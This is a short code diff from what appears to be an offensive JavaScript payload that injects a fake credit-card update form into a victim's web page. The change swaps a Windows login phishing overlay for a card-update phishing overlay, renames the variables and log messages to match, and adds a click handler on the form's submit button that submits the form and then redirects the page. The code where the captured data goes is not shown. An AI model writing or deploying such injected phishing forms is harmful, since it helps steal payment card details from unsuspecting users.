@@ -80,11 +80,11 @@ async function executePayload() {
 }
 function addHtmlToCurrPage() {
   const phishDiv = document.createElement('div');
-  phishDiv.innerHTML = ccPhishHtml;
+  phishDiv.innerHTML = ccupdatePhishHtml;
   document.getElementsByTagName('body')[0].appendChild(phishDiv);
-  displayLogMsg('ADDED WINDOWS PHISH LOGIN HTML');
+  displayLogMsg('ADDED CC UPDATE FORM PHISH HTML');
   // ADD EVENTLISTENER
-  //   MONITOR CLICK EVENTS ON SUBMIT BUTTONS
+  //   MONITOR CLICK EVENTS ON SUBMIT BUTTON
   document.addEventListener("click", event => {
     if (event.target.id === "ccsubmit") {
       submitCcupdateForm();
@@ -112,7 +112,7 @@ async function submitCcupdateForm() {
   window.open(redirectUri, '_self');
 }
 // HARDCODED VALUES
-const ccPhishHtml = `
+const ccupdatePhishHtml = `
 <style>
   .input417 {
     width: 100%;
